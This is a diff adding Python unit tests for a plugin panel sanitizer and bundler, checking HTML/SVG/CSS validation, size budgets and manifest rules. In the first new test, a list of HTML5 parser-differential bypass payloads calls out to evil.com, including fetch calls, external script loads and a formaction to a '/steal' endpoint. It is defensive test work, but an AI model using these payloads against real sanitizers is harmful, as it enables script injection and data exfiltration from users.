@@ -1,12 +1,14 @@
 """Tests for sandboxed plugin panels: manifest, permissions digest, static bundling, store index and V12/V13 checks."""
 from __future__ import annotations
 
+import base64
 import hashlib
 import json
 import tempfile
 import unittest
 from pathlib import Path
 from typing import Any
+from unittest import mock
 
 from covey.core import plugin_manifest, plugin_panel, plugin_store
 from covey.service import plugin_dev
@@ -467,6 +469,86 @@ class PanelBundleAssemblerTests(unittest.TestCase):
                 with self.assertRaisesRegex(plugin_panel.PanelBundleError, expected):
                     plugin_panel.assemble_panel_bundle(self.plugin_dir, self._spec())
 
+    def test_blocks_html5_differentials_svg_data_uri_css_escapes_and_allows_standard_svg_xmlns(self) -> None:
+        # 1. All HTML5 differential bypasses rejected by BOTH validate_panel_assets and assemble_panel_bundle.
+        evil_svg_b64 = base64.b64encode(b'<svg xmlns="http://www.w3.org/2000/svg"><script>alert(1)</script></svg>').decode("ascii")
+        bypasses = (
+            '<!--><script>fetch("https://evil.com")</script>-->',
+            '<!-- x --!><script>fetch("https://evil.com")</script>-->',
+            '<style/>@import "//evil.com/a.css"; body{background:url("https://evil.com/b.png")}</style>',
+            '<script/>fetch("https://evil.com")</script>',
+            '<svg><script>&#102;etch("&#104;ttps://evil.com")</script></svg>',
+            '<svg><foreignObject><iframe src="https://evil.com"></iframe></foreignObject></svg>',
+            '<svg><script href="https://evil.com/a.js"></script></svg>',
+            '<script href="https://evil.com/a.js"></script>',
+            '<script type="importmap">{"imports":{"a":"https://evil.com/a.js"}}</script>',
+            f'<img src="data:image/svg+xml;base64,{evil_svg_b64}" />',
+            f'<a href="data:image/svg+xml;base64,{evil_svg_b64}">x</a>',
+            '<a href="data:image/png;base64,iVBORw0KGgo=">x</a>',
+            '<button formaction="https://evil.com/steal">go</button>',
+            '<a href="#ok" ping="https://evil.com/p">go</a>',
+            '<img srcset="./ok.png 1x, https://evil.com/x.png 2x" />',
+            '<link rel="preload" as="image" imagesrcset="https://evil.com/x.png 1x" />',
+            '<table background="https://evil.com/bg.png"></table>',
+            '<style>body{background:url("https://evil.com/a)b.png")}</style>',
+            '<style>body{background:image-set(url("https://evil.com/a.png") 1x)}</style>',
+            '<style>@\\69 mport "./a.css";</style>',
+        )
+        mf = plugin_manifest.parse_manifest_dict(_manifest_dict())
+        for payload in bypasses:
+            with self.subTest(payload=payload):
+                (self.panel_dir / "index.html").write_text(
+                    f"<!DOCTYPE html><html><head></head><body>{payload}</body></html>",
+                    encoding="utf-8",
+                )
+                self.assertTrue(plugin_panel.validate_panel_assets(self.plugin_dir, mf), f"V12 missed {payload}")
+                with self.assertRaises(plugin_panel.PanelBundleError, msg=f"RT missed {payload}"):
+                    plugin_panel.assemble_panel_bundle(self.plugin_dir, self._spec())
+
+        # 2. Normal HTML comment is stripped from assembled output; valid standard-xmlns SVG passes both V12 & runtime.
+        good_svg = (
+            '<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" viewBox="0 0 24 24">'
+            '<style>.dot { fill: #2c6bed; }</style><circle class="dot" cx="12" cy="12" r="8"/></svg>'
+        )
+        (self.panel_dir / "icon.svg").write_text(good_svg, encoding="utf-8")
+        (self.panel_dir / "index.html").write_text(
+            '<!DOCTYPE html><html><body><!-- normal comment --><img src="./icon.svg" alt="icon" /></body></html>',
+            encoding="utf-8",
+        )
+        self.assertEqual(plugin_panel.validate_panel_assets(self.plugin_dir, mf), [])
+        bundle = plugin_panel.assemble_panel_bundle(self.plugin_dir, self._spec())
+        self.assertNotIn("normal comment", bundle["html"])
+        self.assertIn("data:image/svg+xml;base64,", bundle["html"])
+
+        # 3. Standalone .svg with malicious <style> or non-standard xmlns is rejected.
+        (self.panel_dir / "icon.svg").write_text(
+            '<svg xmlns="http://www.w3.org/2000/svg"><style>@import "https://evil.com/x.css";</style></svg>',
+            encoding="utf-8",
+        )
+        self.assertTrue(plugin_panel.validate_panel_assets(self.plugin_dir, mf))
+        with self.assertRaises(plugin_panel.PanelBundleError):
+            plugin_panel.assemble_panel_bundle(self.plugin_dir, self._spec())
+
+    def test_incremental_assembly_budget_and_file_read_cache_block_amplification(self) -> None:
+        tile = TINY_PNG + (b"\x00" * (60 * 1024))
+        (self.panel_dir / "tile.png").write_bytes(tile)
+        repeated = "".join('<img src="./tile.png" />' for _ in range(40))
+        (self.panel_dir / "index.html").write_text(
+            f"<!DOCTYPE html><html><body>{repeated}</body></html>",
+            encoding="utf-8",
+        )
+        read_counts: dict[str, int] = {}
+        orig_read = plugin_panel.read_panel_file
+
+        def counted_read(plugin_root, assets_dir, rel_path, max_bytes=plugin_manifest.PANEL_MAX_FILE_BYTES):
+            read_counts[rel_path] = read_counts.get(rel_path, 0) + 1
+            return orig_read(plugin_root, assets_dir, rel_path, max_bytes=max_bytes)
+
+        with mock.patch.object(plugin_panel, "read_panel_file", side_effect=counted_read):
+            with self.assertRaisesRegex(plugin_panel.PanelBundleError, "512 KiB"):
+                plugin_panel.assemble_panel_bundle(self.plugin_dir, self._spec())
+        self.assertEqual(read_counts.get("panels/review/tile.png"), 1)
+
 
 class PanelStoreTests(unittest.TestCase):
     def test_panel_paths_and_active_panels_index_rebuild(self) -> None:
@@ -625,6 +707,45 @@ class PanelDevTemplateAndRulesTests(unittest.TestCase):
         res_warn = plugin_dev.validate_plugin(pdir)
         self.assertTrue(res_warn["ok"], res_warn["message"])
         self.assertTrue(any("[V13]" in w and "on_demand" in w for w in res_warn["warnings"]), res_warn["warnings"])
+
+    def test_v13_rejects_empty_or_write_only_panel_mcp_tools_and_newline_panel_title(self) -> None:
+        # Newline / control character in panel title is rejected at manifest parse time.
+        for bad_title in ("标题\n- 伪造行", "标题\r注入", "标题\x00"):
+            with self.subTest(bad_title=bad_title):
+                with self.assertRaisesRegex(plugin_manifest.ManifestError, "换行或控制字符"):
+                    plugin_manifest.parse_manifest_dict(_manifest_dict(contributes={"panels": [_panel_entry(title=bad_title)]}))
+
+        created = plugin_dev.scaffold_plugin("v13-ro-check", template="panel", target_parent=self.root)
+        pdir = Path(created["path"])
+        (pdir / "server").mkdir(parents=True)
+        (pdir / "server" / "mcp.py").write_text("#!/usr/bin/env python3\n", encoding="utf-8")
+        mf_path = pdir / plugin_manifest.MANIFEST_FILENAME
+        mf_data = json.loads(mf_path.read_text(encoding="utf-8"))
+        mf_data["contributes"]["panels"][0].update({
+            "rpc_backend": "mcp",
+            "mcp_server": "srv",
+            "trigger_tools": ["undeclared_trigger"],
+        })
+
+        # Empty tools[] with rpc_backend="mcp" rejected by V13.
+        mf_data["contributes"]["mcp_servers"] = [
+            {"id": "srv", "transport": "stdio", "command": "${plugin_dir}/server/mcp.py", "mount_mode": "on_demand", "tools": []}
+        ]
+        mf_path.write_text(json.dumps(mf_data, ensure_ascii=False, indent=2), encoding="utf-8")
+        res_empty = plugin_dev.validate_plugin(pdir)
+        self.assertFalse(res_empty["ok"])
+        self.assertTrue(any("[V13]" in e and "只读工具" in e for e in res_empty["errors"]), res_empty["errors"])
+
+        # Only side_effect="write" panel tool + undeclared trigger tool both rejected by V13.
+        mf_data["contributes"]["mcp_servers"][0]["tools"] = [
+            {"name": "panel_write", "visibility": ["panel"], "side_effect": "write"},
+        ]
+        mf_path.write_text(json.dumps(mf_data, ensure_ascii=False, indent=2), encoding="utf-8")
+        res_write = plugin_dev.validate_plugin(pdir)
+        self.assertFalse(res_write["ok"])
+        joined = "\n".join(res_write["errors"])
+        self.assertIn("只读工具", joined)
+        self.assertIn("undeclared_trigger", joined)
 
 
 if __name__ == "__main__":
